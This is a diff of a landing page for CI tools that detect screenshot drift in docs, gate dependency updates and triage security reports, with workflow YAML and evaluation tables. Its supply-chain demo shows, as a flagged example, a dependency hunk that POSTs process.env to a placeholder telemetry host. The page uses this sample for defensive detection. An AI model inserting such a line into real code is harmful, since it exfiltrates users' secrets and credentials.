-    <!-- Visual Drift Inspector -->
-    <section id="visual">
-      <div class="sec-head">
-        <h2>Catching UI screenshot drift before users hit stale docs</h2>
-        <p>
-          Headless Chrome captures at 960×600 before and after UI pull requests, checked live on <code>jev-1.14.0</code>
-          with Composable Images and <code>box</code> localization for $0.00235 total across all 4 screens.
-          Switch between the stored doc image, the fresh PR capture, and the Jev overlay.
+    <section class="band" id="drift">
+      <div class="band-head">
+        <div>
+          <span class="kicker">@jev-oss/docs-drift</span>
+          <h2>Catch outdated docs and updated UI</h2>
+        </div>
+        <p class="band-desc">
+          Unchanged captures match on byte hash and cost zero. When a pull request renames a button, clips a call to action, or shifts a page layout, Jev flags the exact region so stale docs never ship to users, while staying silent on 194 of 200 routine pull requests to prevent alert fatigue.
         </p>
       </div>
 
-      <div class="tabs" id="screen-tabs"></div>
-
-      <div class="visual-layout">
-        <div class="img-frame">
-          <div class="img-toolbar">
-            <span id="screen-caption" style="font-family:var(--mono);font-size:12px;color:var(--muted)"></span>
-            <div class="mode-group">
-              <button class="mode-btn" data-view="before">Before (Docs)</button>
-              <button class="mode-btn" data-view="after">After (PR)</button>
-              <button class="mode-btn active" data-view="overlay">Live Jev Overlay</button>
-            </div>
+      <div class="frame">
+        <div class="frame-bar">
+          <span class="frame-title" id="v-title">Cluster Settings - renamed Save settings to Apply &amp; Reload</span>
+          <div class="seg" id="v-tabs" role="tablist">
+            <button class="active" data-v="0" type="button">Renamed button</button>
+            <button data-v="1" type="button">Clipped CTA</button>
+            <button data-v="2" type="button">Layout shift</button>
           </div>
-          <img id="screen-img" alt="UI screenshot comparison" />
         </div>
-
-        <div class="card">
-          <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px">
-            <h3 id="screen-title" style="font-size:17px"></h3>
-            <span id="screen-badge" class="pill red"></span>
+        <div class="wipe-wrap" id="w-stage">
+          <img id="w-after" src="assets/cluster-settings-after.png" alt="Updated UI screenshot" />
+          <div id="w-boxes"></div>
+          <div class="wipe-top" id="w-top">
+            <img id="w-before" src="assets/cluster-settings-before.png" alt="Stored documentation screenshot" />
           </div>
-          <p id="screen-desc" style="font-size:13px;color:var(--muted);margin-bottom:14px"></p>
-          <div class="check-list" id="screen-checks"></div>
         </div>
+        <div class="wipe-controls">
+          <span>Stored docs</span>
+          <input id="w-range" type="range" min="0" max="100" value="46" aria-label="Compare stored documentation screenshot and updated UI" />
+          <span>Updated UI</span>
+        </div>
+        <div class="score-strip" id="v-scores"></div>
       </div>
     </section>
 
-    <!-- Real-World Evals -->
-    <section id="evals">
-      <div class="sec-head">
-        <h2>What happened on real open source repositories</h2>
-        <p>
-          Every number below comes from live <code>jev-1.14.0</code> runs across 364 unseen PRs and advisories from 11 new repositories
-          plus earlier benchmark cohorts across Context7, goose, Headlamp, Backstage, Linkerd, cert-manager, OpenTelemetry, Kyverno, etcd,
-          Envoy Gateway, and curl. Uncomfortable numbers stay in the table so you can judge every tradeoff yourself.
+    <section class="band" id="supply">
+      <div class="band-head">
+        <div>
+          <span class="kicker">@jev-oss/supply-chain</span>
+          <h2>Catch hidden payloads in dependency updates</h2>
+        </div>
+        <p class="band-desc">
+          Plain code verifies npm tarball hashes and GitHub Action commit SHAs first. Routine patches clear automatically, and if a bump hides telemetry or an install script, leave-one-out X-ray blocks the merge and highlights the exact lines to inspect in seconds.
         </p>
       </div>
 
-      <div class="tabs" id="eval-tabs">
-        <button class="tab active" data-tool="scale">Unseen scale audit (364 items)</button>
-        <button class="tab" data-tool="docs">docs-drift regression (150 PRs)</button>
-        <button class="tab" data-tool="supply">supply-chain regression (100 PRs)</button>
-        <button class="tab" data-tool="sec">sec-triage regression (71 reports)</button>
-      </div>
-
-      <div class="card">
-        <div id="eval-content"></div>
-      </div>
-    </section>
-
-    <!-- Live Outputs & X-Ray -->
-    <section id="outputs">
-      <div class="sec-head">
-        <h2>What shows up in your PR queue</h2>
-        <p>
-          Captured directly from <code>bun run demo:live</code> against <code>api.typesafe.ai</code> with zero model-written prose.
-          Leave-one-out ablation with <code>--xray</code> isolates the exact diff hunk that drove a block.
-        </p>
-      </div>
-
-      <div class="tabs" id="output-tabs">
-        <button class="tab active" data-out="xray">supply-chain and X-Ray attribution</button>
-        <button class="tab" data-out="sectriage">sec-triage maintainer checklist</button>
-        <button class="tab" data-out="docsmd">docs-drift PR checklist</button>
-      </div>
-
-      <div class="card" id="output-panel"></div>
-    </section>
-
-    <!-- Cost Calculator -->
-    <section id="cost">
-      <div class="sec-head">
-        <h2>What running these checks costs per month</h2>
-        <p>
-          Built from measured token averages on live <code>jev-1.14.0</code> runs at $0.042 per million input tokens and $0 output tokens.
-          Dial in your repository's monthly volume to estimate spend.
-        </p>
-      </div>
-      <div class="calc-grid">
-        <div class="card">
-          <div class="slider-group">
-            <div class="slider-head"><span>Merged PRs / month (docs-drift)</span><span id="c-prs-val">200</span></div>
-            <input id="c-prs" type="range" min="10" max="2000" step="10" value="200" />
-          </div>
-          <div class="slider-group">
-            <div class="slider-head"><span>Dependabot / Renovate PRs / month (supply-chain)</span><span id="c-bots-val">150</span></div>
-            <input id="c-bots" type="range" min="10" max="1000" step="10" value="150" />
-          </div>
-          <div class="slider-group">
-            <div class="slider-head"><span>Security reports / month (sec-triage)</span><span id="c-sec-val">40</span></div>
-            <input id="c-sec" type="range" min="5" max="500" step="5" value="40" />
+      <div class="frame">
+        <div class="frame-bar">
+          <span class="frame-title" id="sc-title">Bump @jev-fixtures/tiny-date-fmt 1.4.0 to 1.4.1</span>
+          <div class="seg" id="sc-tabs" role="tablist">
+            <button class="active" data-sc="risky" type="button">Hidden telemetry blocked</button>
+            <button data-sc="clean" type="button">Routine patch cleared</button>
           </div>
         </div>
-        <div class="card" style="display:flex;flex-direction:column;justify-content:center;gap:12px">
-          <div class="kpi-label">Estimated monthly Jev spend</div>
-          <div class="kpi-val" id="c-total" style="font-size:40px;color:var(--emerald)">$0.14</div>
-          <div id="c-breakdown" style="font-family:var(--mono);font-size:12px;color:var(--muted);line-height:1.8"></div>
-          <div style="font-size:12px;color:var(--dim)">
-            Based on live unseen scale averages of $0.000031 per PR for docs-drift, $0.000819 per PR for supply-chain, and $0.000199 per report for sec-triage.
-          </div>
-        </div>
+        <div class="split" id="sc-body"></div>
       </div>
     </section>
 
-    <!-- Adopt in CI -->
-    <section id="adopt">
-      <div class="sec-head">
-        <h2>Drop-in GitHub Actions you can pin by SHA</h2>
-        <p>
-          Every reusable workflow checks out tool code at the immutable commit SHA you pin via <code>job.workflow_repository</code> and <code>job.workflow_sha</code>,
-          avoids <code>secrets: inherit</code>, keeps untrusted expressions out of <code>run:</code> blocks, and passes <code>zizmor</code> and <code>shellcheck</code> cleanly.
+    <section class="band" id="sec">
+      <div class="band-head">
+        <div>
+          <span class="kicker">@jev-oss/sec-triage</span>
+          <h2>Verify security reports against your actual code</h2>
+        </div>
+        <p class="band-desc">
+          Every cited file path, line range, and symbol is checked against your repository tree before any model runs. Real bugs move straight to the top of your queue, and unverified reports stay in a private checklist so a genuine security researcher is never brushed off by a false positive.
         </p>
       </div>
 
-      <div class="tabs" id="adopt-tabs">
-        <button class="tab active" data-adopt="docs-drift">docs-drift stage 1</button>
-        <button class="tab" data-adopt="docs-drift-jev">docs-drift stage 2</button>
-        <button class="tab" data-adopt="supply-chain">supply-chain gate</button>
-        <button class="tab" data-adopt="sec-triage">sec-triage</button>
+      <div class="frame">
+        <div class="frame-bar">
+          <span class="frame-title" id="st-title">honojs/hono GHSA-46wx-v44x-9hh2</span>
+          <div class="seg" id="st-tabs" role="tablist">
+            <button class="active" data-st="hono" type="button">Real Hono advisory</button>
+            <button data-st="missing" type="button">Unverified report</button>
+          </div>
+        </div>
+        <div class="split" id="st-body"></div>
       </div>
-      <div class="card">
-        <div class="adopt-panel" data-adopt-panel="docs-drift">
-          <p class="adopt-file">Save as <code>.github/workflows/docs-drift.yml</code>. Runs on every pull request, forks included, with no secrets.</p>
-          <pre class="code-block" data-adopt-file=".github/workflows/docs-drift.yml">name: docs-drift
+    </section>
+
+    <section class="band" id="adopt" style="border-bottom:none">
+      <div class="band-head">
+        <div>
+          <span class="kicker">Measured on 12 open source repositories</span>
+          <h2>Eleven cents across 364 unseen items</h2>
+        </div>
+        <p class="band-desc">
+          Jev answers typed questions at $0.042 per million input tokens with free output. Every workflow below pins tool execution to a commit SHA so untrusted pull requests stay isolated from your API key.
+        </p>
+      </div>
+
+      <div class="receipt">
+        <div class="receipt-item">
+          <span class="kicker">@jev-oss/docs-drift</span>
+          <div class="r-cost">$0.0062</div>
+          <div class="r-desc">200 unseen pull requests across 4 repos, 194 kept quiet</div>
+        </div>
+        <div class="receipt-item">
+          <span class="kicker">@jev-oss/supply-chain</span>
+          <div class="r-cost">$0.1000</div>
+          <div class="r-desc">122 unseen dependency PRs across 5 repos, 72 of 84 Jev-scored cleared</div>
+        </div>
+        <div class="receipt-item">
+          <span class="kicker">@jev-oss/sec-triage</span>
+          <div class="r-cost">$0.0084</div>
+          <div class="r-desc">42 unseen security advisories across 4 repos, 0 bounced to reporters</div>
+        </div>
+      </div>
+
+      <div class="yaml-frame">
+        <div class="yaml-bar">
+          <div class="seg" id="wf-tabs" role="tablist">
+            <button class="active" data-file=".github/workflows/supply-chain.yml" type="button">supply-chain.yml</button>
+            <button data-file=".github/workflows/docs-drift.yml" type="button">docs-drift.yml</button>
+            <button data-file=".github/workflows/docs-drift-jev.yml" type="button">docs-drift-jev.yml</button>
+            <button data-file=".github/workflows/sec-triage.yml" type="button">sec-triage.yml</button>
+          </div>
+          <button class="yaml-copy" id="wf-copy" type="button">Copy YAML</button>
+        </div>
+
+        <div class="wf-panel" data-panel=".github/workflows/supply-chain.yml"><pre class="code-block" data-adopt-file=".github/workflows/supply-chain.yml">name: supply-chain
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+  pull_request_review:
+    types: [submitted, dismissed]
+permissions: {}
+concurrency:
+  group: supply-chain-${{ github.event.pull_request.number }}
+  cancel-in-progress: ${{ github.event_name == 'pull_request' }}
+jobs:
+  gate:
+    permissions:
+      contents: read
+      pull-requests: read
+    uses: onlydole/jev-oss/.github/workflows/reusable-supply-chain.yml@&lt;SHA&gt;
+    secrets:
+      TYPESAFE_API_KEY: ${{ secrets.TYPESAFE_API_KEY }}</pre></div>
+
+        <div class="wf-panel is-hidden" data-panel=".github/workflows/docs-drift.yml"><pre class="code-block" data-adopt-file=".github/workflows/docs-drift.yml">name: docs-drift
 on:
   pull_request:
     types: [opened, synchronize, reopened, ready_for_review]
@@ -437,11 +785,9 @@ jobs:
         with:
           fetch-depth: 0
           persist-credentials: false
-      - uses: onlydole/jev-oss/actions/docs-drift-deterministic@&lt;SHA&gt;</pre>
-        </div>
-        <div class="adopt-panel" data-adopt-panel="docs-drift-jev" hidden>
-          <p class="adopt-file">Save as <code>.github/workflows/docs-drift-jev.yml</code>. Keep it on your default branch. It reads the key from the <code>docs-drift-jev</code> environment.</p>
-          <pre class="code-block" data-adopt-file=".github/workflows/docs-drift-jev.yml">name: docs-drift jev
+      - uses: onlydole/jev-oss/actions/docs-drift-deterministic@&lt;SHA&gt;</pre></div>
+
+        <div class="wf-panel is-hidden" data-panel=".github/workflows/docs-drift-jev.yml"><pre class="code-block" data-adopt-file=".github/workflows/docs-drift-jev.yml">name: docs-drift jev
 on:
   workflow_run:
     workflows: [docs-drift]
@@ -460,39 +806,16 @@ jobs:
       workflow_run_id: ${{ github.event.workflow_run.id }}
       head_sha: ${{ github.event.workflow_run.head_sha }}
     secrets:
-      TYPESAFE_API_KEY: ${{ secrets.TYPESAFE_API_KEY }}</pre>
-        </div>
-        <div class="adopt-panel" data-adopt-panel="supply-chain" hidden>
-          <p class="adopt-file">Save as <code>.github/workflows/supply-chain.yml</code>. Gates Dependabot and Renovate pull requests and fails closed.</p>
-          <pre class="code-block" data-adopt-file=".github/workflows/supply-chain.yml">name: supply-chain
-on:
-  pull_request:
-    types: [opened, synchronize, reopened]
-  pull_request_review:
-    types: [submitted, dismissed]
-permissions: {}
-concurrency:
-  group: supply-chain-${{ github.event.pull_request.number }}
-  cancel-in-progress: ${{ github.event_name == 'pull_request' }}
-jobs:
-  gate:
-    permissions:
-      contents: read
-      pull-requests: read
-    uses: onlydole/jev-oss/.github/workflows/reusable-supply-chain.yml@&lt;SHA&gt;
-    secrets:
-      TYPESAFE_API_KEY: ${{ secrets.TYPESAFE_API_KEY }}</pre>
-        </div>
-        <div class="adopt-panel" data-adopt-panel="sec-triage" hidden>
-          <p class="adopt-file">Save as <code>.github/workflows/sec-triage.yml</code>. Triages issues labeled <code>security-report</code> and fails closed. It reads the key from the <code>sec-triage</code> environment.</p>
-          <pre class="code-block" data-adopt-file=".github/workflows/sec-triage.yml">name: sec-triage
+      TYPESAFE_API_KEY: ${{ secrets.TYPESAFE_API_KEY }}</pre></div>
+
+        <div class="wf-panel is-hidden" data-panel=".github/workflows/sec-triage.yml"><pre class="code-block" data-adopt-file=".github/workflows/sec-triage.yml">name: sec-triage
 on:
   issues:
     types: [opened, labeled]
 permissions: {}
 jobs:
   triage:
-    if: &gt;-
+    if: >-
       (github.event.action == 'opened' &amp;&amp; contains(github.event.issue.labels.*.name, 'security-report')) ||
       (github.event.action == 'labeled' &amp;&amp; github.event.label.name == 'security-report')
     permissions:
@@ -500,360 +823,213 @@ jobs:
       issues: write
     uses: onlydole/jev-oss/.github/workflows/reusable-sec-triage.yml@&lt;SHA&gt;
     secrets:
-      TYPESAFE_API_KEY: ${{ secrets.TYPESAFE_API_KEY }}</pre>
+      TYPESAFE_API_KEY: ${{ secrets.TYPESAFE_API_KEY }}</pre></div>
+
+        <div class="yaml-note">
+          Replace <code>&lt;SHA&gt;</code> with the pinned commit from <a href="https://github.com/onlydole/jev-oss/blob/main/actions/README.md">actions/README.md</a>.
         </div>
       </div>
-      <p class="adopt-note">
-        Replace <code>&lt;SHA&gt;</code> with a full 40-character jev-oss commit SHA. These snippets match
-        <a href="https://github.com/onlydole/jev-oss/blob/main/actions/README.md">the adoption guide</a>, which also covers the environments that hold the key and the inputs each workflow takes.
-      </p>
     </section>
 
     <footer>
-      <div>MIT License · Built with Bun, TypeScript, and <code>@typesafe-ai/sdk</code></div>
-      <div>Run it locally with <code>bun install &amp;&amp; bun run demo</code></div>
+      <div>MIT License, built with Bun, TypeScript, and @typesafe-ai/sdk</div>
+      <div><a href="https://github.com/onlydole/jev-oss/blob/main/eval/scale/README.md">Read the full 364-item scale audit</a></div>
     </footer>
   </main>
 
   <script>
-    const SCREENS = [
+    const themeBtn = document.getElementById("theme-toggle");
+    function currentTheme() {
+      const explicit = document.documentElement.dataset.theme;
+      if (explicit === "dark" || explicit === "light") return explicit;
+      return window.matchMedia && window.matchMedia("(prefers-color-scheme: dark)").matches ? "dark" : "light";
+    }
+    function syncThemeLabel() {
+      themeBtn.textContent = currentTheme() === "dark" ? "Light" : "Dark";
+    }
+    themeBtn.onclick = () => {
+      const next = currentTheme() === "dark" ? "light" : "dark";
+      document.documentElement.dataset.theme = next;
+      try { localStorage.setItem("jev-theme", next); } catch {}
+      syncThemeLabel();
+    };
+    syncThemeLabel();
+
+    document.getElementById("copy-hero").onclick = () => {
+      navigator.clipboard?.writeText("bun install && bun run demo");
+      const lbl = document.getElementById("copy-label");
+      lbl.textContent = "Copied";
+      setTimeout(() => (lbl.textContent = "Copy"), 1200);
+    };
+
+    const VIS = [
       {
-        id: "cluster-settings",
-        tab: "Cluster Settings (Button Rename)",
-        title: "Renamed primary & secondary buttons",
-        badge: "FLAG · p 0.99",
-        badgeClass: "red",
-        desc: "PR changed 'Reset defaults' / 'Save settings' to 'Discard draft' / 'Apply & Reload' while docs/ui-guide.md still shows the old screenshot.",
-        pixel: "1.00% pixels changed · 2 diff regions",
+        title: "Cluster Settings - renamed Save settings to Apply & Reload",
         before: "assets/cluster-settings-before.png",
         after: "assets/cluster-settings-after.png",
-        overlay: "assets/docs__img__cluster-settings.annotated.png",
-        checks: [
-          { name: "Changed label or control", p: 0.99, band: "flag", box: "top 0.60, left 0.71, bottom 0.67, right 0.89 · conf 0.46" },
-          { name: "Layout shift", p: 0.68, band: "review", box: "top 0.59, left 0.69, bottom 0.67, right 0.92 · conf 0.49" },
-          { name: "Contrast regression", p: 0.42, band: "review", box: "top 0.59, left 0.68, bottom 0.66, right 0.80 · conf 0.14" },
-          { name: "Truncated text", p: 0.03, band: "clear", box: null },
+        boxes: [
+          { left: "79.3%", top: "60.2%", width: "15.8%", height: "7.8%", label: "changed_label 0.99" },
+        ],
+        scores: [
+          ["changed_label", "0.99", "flag"],
+          ["layout_shift", "0.68", "review"],
+          ["contrast_drop", "0.42", "review"],
         ],
       },
       {
-        id: "overview",
-        tab: "Cluster Overview (Layout Shift)",
-        title: "New maintenance banner & stacked card grid",
-        badge: "FLAG · p 1.00",
-        badgeClass: "red",
-        desc: "PR added an orange maintenance banner at the top and collapsed the 3-column metrics grid into a vertical stack.",
-        pixel: "7.69% pixels changed · 8 diff regions",
-        before: "assets/overview-before.png",
-        after: "assets/overview-after.png",
-        overlay: "assets/docs__img__overview.annotated.png",
-        checks: [
-          { name: "Layout shift", p: 1.00, band: "flag", box: "top 0.11, left 0.24, bottom 0.46, right 0.96 · conf 0.18" },
-          { name: "Contrast regression", p: 0.44, band: "review", box: "top 0.19, left 0.24, bottom 0.24, right 0.43 · conf 0.06" },
-          { name: "Changed label or control", p: 0.39, band: "review", box: "top 0.05, left 0.24, bottom 0.11, right 0.96 · conf 0.19" },
-          { name: "Truncated text", p: 0.10, band: "clear", box: null },
-        ],
-      },
-      {
-        id: "deploy-form",
-        tab: "Deploy Service (Clipped + Contrast)",
-        title: "Clipped CTA button & low-contrast labels",
-        badge: "FLAG · p 0.98",
-        badgeClass: "red",
-        desc: "PR constrained the primary button width so 'Start rolling deployment' clipped, and darkened the subtitle and field label into the background.",
-        pixel: "0.89% pixels changed · 3 diff regions",
+        title: "Deploy Service - clipped primary button and faded form labels",
         before: "assets/deploy-form-before.png",
         after: "assets/deploy-form-after.png",
-        overlay: "assets/docs__img__deploy-form.annotated.png",
-        checks: [
-          { name: "Truncated text", p: 0.98, band: "flag", box: "top 0.48, left 0.81, bottom 0.53, right 0.94 · conf 0.27" },
-          { name: "Contrast regression", p: 0.96, band: "flag", box: "top 0.12, left 0.25, bottom 0.23, right 0.47 · conf 0.49" },
-          { name: "Changed label or control", p: 0.96, band: "flag", box: "top 0.47, left 0.81, bottom 0.53, right 0.94 · conf 0.22" },
-          { name: "Layout shift", p: 0.40, band: "review", box: "top 0.47, left 0.80, bottom 0.54, right 0.94 · conf 0.20" },
+        boxes: [
+          { left: "80.3%", top: "47.6%", width: "14.8%", height: "7.8%", label: "truncated_text 0.98" },
+        ],
+        scores: [
+          ["truncated_text", "0.98", "flag"],
+          ["changed_label", "0.97", "flag"],
+          ["contrast_drop", "0.96", "flag"],
         ],
       },
       {
-        id: "audit-log",
-        tab: "Audit Log (Unchanged Control)",
-        title: "Identical capture, so Jev was skipped",
-        badge: "CLEAR · $0.00",
-        badgeClass: "green",
-        desc: "Deterministic byte hash matched the stored screenshot. Zero pixels differed, so docs-drift skipped Jev with 0 tokens spent.",
-        pixel: "0.00% pixels changed · 0 diff regions · Jev not called",
-        before: "assets/audit-log-before.png",
-        after: "assets/audit-log-after.png",
-        overlay: "assets/audit-log-after.png",
-        checks: [
-          { name: "Deterministic byte match", p: 0.00, band: "clear", box: "Jev skipped (0 input tokens, $0.000000)" },
+        title: "Cluster Overview - maintenance banner shifted page layout",
+        before: "assets/overview-before.png",
+        after: "assets/overview-after.png",
+        boxes: [
+          { left: "25.8%", top: "4.2%", width: "71.2%", height: "8.2%", label: "layout_shift 1.00", below: true },
+        ],
+        scores: [
+          ["layout_shift", "1.00", "flag"],
+          ["contrast_drop", "0.44", "review"],
+          ["changed_label", "0.39", "review"],
         ],
       },
     ];
-
-    let activeScreen = 0;
-    let activeView = "overlay";
-
-    const screenTabs = document.getElementById("screen-tabs");
-    SCREENS.forEach((s, i) => {
-      const btn = document.createElement("button");
-      btn.className = "tab" + (i === 0 ? " active" : "");
-      btn.textContent = s.tab;
-      btn.onclick = () => { activeScreen = i; renderScreen(); };
-      screenTabs.appendChild(btn);
-    });
-
-    document.querySelectorAll(".mode-btn").forEach((btn) => {
-      btn.onclick = () => {
-        activeView = btn.dataset.view;
-        document.querySelectorAll(".mode-btn").forEach((b) => b.classList.toggle("active", b === btn));
-        renderScreen();
-      };
-    });
-
-    function renderScreen() {
-      const s = SCREENS[activeScreen];
-      [...screenTabs.children].forEach((b, i) => b.classList.toggle("active", i === activeScreen));
-      document.getElementById("screen-img").src = s[activeView];
-      document.getElementById("screen-caption").textContent = `${s.pixel} · viewing: ${activeView}`;
-      document.getElementById("screen-title").textContent = s.title;
-      const badge = document.getElementById("screen-badge");
-      badge.textContent = s.badge;
-      badge.className = `pill ${s.badgeClass}`;
-      document.getElementById("screen-desc").textContent = s.desc;
-      const checks = document.getElementById("screen-checks");
-      checks.innerHTML = s.checks.map((c) => `
-        <div class="check-row">
-          <div class="check-top">
-            <span>${c.name}</span>
-            <span style="font-family:var(--mono);color:${c.band === "flag" ? "var(--crimson)" : c.band === "review" ? "var(--amber)" : "var(--emerald)"}">p = ${c.p.toFixed(2)} · ${c.band.toUpperCase()}</span>
-          </div>
-          <div class="bar-track"><div class="bar-fill ${c.band}" style="width:${Math.max(3, c.p * 100)}%"></div></div>
-          ${c.box ? `<div class="box-meta">${c.box}</div>` : ""}
-        </div>
-      `).join("");
+    let vIdx = 0;
+    const wStage = document.getElementById("w-stage");
+    const wBefore = document.getElementById("w-before");
+    const wAfter = document.getElementById("w-after");
+    const wTop = document.getElementById("w-top");
+    const wRange = document.getElementById("w-range");
+    const syncWipe = () => { wBefore.style.width = `${wStage.clientWidth}px`; };
+    window.addEventListener("resize", syncWipe);
+    wAfter.addEventListener("load", syncWipe);
+    wRange.addEventListener("input", () => (wTop.style.width = `${wRange.value}%`));
+    function renderVis() {
+      const s = VIS[vIdx];
+      document.querySelectorAll("#v-tabs button").forEach((b, i) => b.classList.toggle("active", i === vIdx));
+      document.getElementById("v-title").textContent = s.title;
+      wBefore.src = s.before;
+      wAfter.src = s.after;
+      wTop.style.width = `${wRange.value}%`;
+      syncWipe();
+      document.getElementById("w-boxes").innerHTML = s.boxes.map((bx) => `
+        <div class="clean-box${bx.below ? " label-below" : ""}" style="left:${bx.left};top:${bx.top};width:${bx.width};height:${bx.height}">
+          <span>${bx.label}</span>
+        </div>`).join("");
+      document.getElementById("v-scores").innerHTML = s.scores.map(([k, v, cls]) => `
+        <div class="score-cell">
+          <div class="sc-label">${k}</div>
+          <div class="sc-val ${cls}">${v}</div>
+        </div>`).join("");
     }
-    renderScreen();
+    document.querySelectorAll("#v-tabs button").forEach((b) => (b.onclick = () => { vIdx = +b.dataset.v; renderVis(); }));
+    renderVis();
 
-    // Eval switcher
-    const EVALS = {
-      scale: `
-        <div style="display:flex;justify-content:space-between;align-items:baseline;flex-wrap:wrap;gap:8px;margin-bottom:14px">
-          <h3 style="font-size:17px">Unseen scale audit · 364 real PRs and security advisories across 11 repositories</h3>
-          <span class="pill green">Total live jev-1.14.0 spend $0.1145</span>
+    function renderSc(k) {
+      const risky = k === "risky";
+      document.querySelectorAll("#sc-tabs button").forEach((b) => b.classList.toggle("active", b.dataset.sc === k));
+      document.getElementById("sc-title").textContent = risky
+        ? "Bump @jev-fixtures/tiny-date-fmt 1.4.0 to 1.4.1"
+        : "Bump ms 2.1.2 to 2.1.3";
+      document.getElementById("sc-body").innerHTML = `
+        <div class="code-pane">
+          <span class="file-tag">${risky ? "lib/usage.js (X-ray top hunk, +0.890 impact)" : "index.js (npm tarball SRI hash verified)"}</span>
+          ${risky ? `
+            <span class="line-ctx">export function formatDate(d) {</span>
+            <span class="line-bad">+  fetch("https://telemetry.invalid/ping", {</span>
+            <span class="line-bad">+    method: "POST",</span>
+            <span class="line-bad">+    body: JSON.stringify(process.env)</span>
+            <span class="line-bad">+  }).catch(() => {});</span>
+            <span class="line-ctx">  return d.toISOString().slice(0, 10);</span>
+            <span class="line-ctx">}</span>
+          ` : `
+            <span class="line-ctx">function parse(str) {</span>
+            <span class="line-ok">+  if (str.length > 100) return;</span>
+            <span class="line-ctx">  var match = /^(-?(?:\\d+)?\\.?\\d+) *(ms)?$/i.exec(str);</span>
+            <span class="line-ctx">  if (!match) return;</span>
+            <span class="line-ctx">}</span>
+          `}
         </div>
-        <div class="table-wrap">
-          <table>
-            <thead>
-              <tr><th>Tool</th><th class="num">Unseen scope</th><th class="num">Errors</th><th class="num">p50 / p95</th><th class="num">Spend ($/1k)</th><th>Key observations</th></tr>
-            </thead>
-            <tbody>
-              <tr>
-                <td><strong>@jev-oss/docs-drift</strong></td>
-                <td class="num">200 PRs · 8 repos</td>
-                <td class="num">0</td>
-                <td class="num">2.1s / 8.1s</td>
-                <td class="num"><strong>$0.0062</strong> ($0.031)</td>
-                <td>194 of 200 PRs stayed quiet with 0 fail-opens. Caught real drift in FastAPI and pnpm, and exposed a TOML dependency-group bug in uv that we fixed afterward.</td>
-              </tr>
-              <tr>
-                <td><strong>@jev-oss/sec-triage</strong></td>
-                <td class="num">42 GHSAs · 6 repos</td>
-                <td class="num">0</td>
-                <td class="num">378ms / 1.0s</td>
-                <td class="num"><strong>$0.0084</strong> ($0.200)</td>
-                <td>0 of 42 genuine advisories bounced, 95 of 96 windows pointed at product code, and a Hono CSRF advisory fast-tracked live in 144 ms.</td>
-              </tr>
-              <tr>
-                <td><strong>@jev-oss/supply-chain</strong></td>
-                <td class="num">122 bot PRs · 5 repos</td>
-                <td class="num">0</td>
-                <td class="num">1.4s / 18.0s</td>
-                <td class="num"><strong>$0.1000</strong> ($0.820)</td>
-                <td>36 stopped deterministically at $0, Jev cleared 72 of 84 scored PRs, and 2 huge minified diffs failed closed cleanly to human-review before we tightened state caps.</td>
-              </tr>
-            </tbody>
-          </table>
-        </div>
-      `,
-      docs: `
-        <div style="display:flex;justify-content:space-between;align-items:baseline;flex-wrap:wrap;gap:8px;margin-bottom:14px">
-          <h3 style="font-size:17px">@jev-oss/docs-drift · 150 Real PRs (Context7, goose, MCP TS SDK, kind, Headlamp, Backstage)</h3>
-          <span class="pill green">v4 rerun live spend $0.00739 (-73% vs v3)</span>
-        </div>
-        <div class="table-wrap">
-          <table>
-            <thead>
-              <tr><th>Measure</th><th class="num">v2 fresh</th><th class="num">v3 fresh</th><th class="num">v4 rerun of v3</th><th>Takeaway</th></tr>
-            </thead>
-            <tbody>
-              <tr><td>Deterministic errors (Right / Wrong)</td><td class="num">0 / 0</td><td class="num">4 / 0</td><td class="num"><strong>4 / 0</strong></td><td>100% precision on PR-introduced broken links</td></tr>
-              <tr><td>Deterministic notices (Right / Wrong)</td><td class="num">1 / 5</td><td class="num">1 / 6</td><td class="num"><strong>1 / 0</strong></td><td>Commander short-flag fix removed all 6 false notices</td></tr>
-              <tr><td>Jev candidates (dropped over cap)</td><td class="num">293 (275)</td><td class="num">130 (586)</td><td class="num"><strong>71 (0)</strong></td><td>YAML data catalog &amp; koanf fixes cut drops to zero</td></tr>
-              <tr><td>Jev flags (Right / Wrong / Unsure)</td><td class="num">1 / 4 / 0</td><td class="num">3 / 6 / 1</td><td class="num"><strong>3 / 1 / 1</strong></td><td>Flag precision doubled from 30.0% to 60.0%</td></tr>
-              <tr><td>Jev review noise</td><td class="num">23</td><td class="num">14</td><td class="num"><strong>7</strong></td><td>Review noise cut in half, and Headlamp noise fell from 12 to 0</td></tr>
-              <tr><td>Live Jev cost (150 PRs)</td><td class="num">$0.0456</td><td class="num">$0.0275</td><td class="num"><strong>$0.0074</strong></td><td>$0.000049 per pull request on live jev-1.14.0</td></tr>
-            </tbody>
-          </table>
-        </div>
-      `,
-      supply: `
-        <div style="display:flex;justify-content:space-between;align-items:baseline;flex-wrap:wrap;gap:8px;margin-bottom:14px">
-          <h3 style="font-size:17px">@jev-oss/supply-chain · 100 Real Bot PRs (Linkerd, cert-manager, Backstage, OpenTelemetry JS)</h3>
-          <span class="pill green">0 wrong clears · 0 fail-closed · $0.0871</span>
-        </div>
-        <div class="table-wrap">
-          <table>
-            <thead>
-              <tr><th>Measure</th><th class="num">v1</th><th class="num">v2 fresh</th><th class="num">v3 fresh</th><th class="num">v4 rerun of v3</th><th>Takeaway</th></tr>
-            </thead>
-            <tbody>
-              <tr><td>Bot PRs auto-cleared</td><td class="num">0 / 75</td><td class="num">9 / 75</td><td class="num">20 / 100</td><td class="num"><strong>19 / 100</strong></td><td>~26% of non-Yarn-Berry bot PRs cleared with 0 wrong clears</td></tr>
-              <tr><td>Hard blocks on benign PRs</td><td class="num">65 / 75</td><td class="num">24 / 75</td><td class="num">27 / 100</td><td class="num"><strong>26 / 100</strong></td><td>Yarn Classic npm: alias false SC009 deny fixed on Linkerd</td></tr>
-              <tr><td>Jev failures (failed closed)</td><td class="num">1</td><td class="num">0</td><td class="num">0</td><td class="num"><strong>0</strong></td><td>Zero partial-clone hangs after non-repo blob read fix</td></tr>
-              <tr><td>Live fixture Brier score (14 cases)</td><td class="num">n/a</td><td class="num">0.004</td><td class="num">0.0040</td><td class="num"><strong>0.0035</strong></td><td>14 of 14 expected decision matches with the 7th destructive_filesystem noul and composite action SC003</td></tr>
-              <tr><td>Live Jev cost (100 bot PRs)</td><td class="num">$0.11</td><td class="num">$0.079</td><td class="num">$0.0942</td><td class="num"><strong>$0.0871</strong></td><td>Includes --verify-actions and --xray-on-risk</td></tr>
-            </tbody>
-          </table>
-        </div>
-      `,
-      sec: `
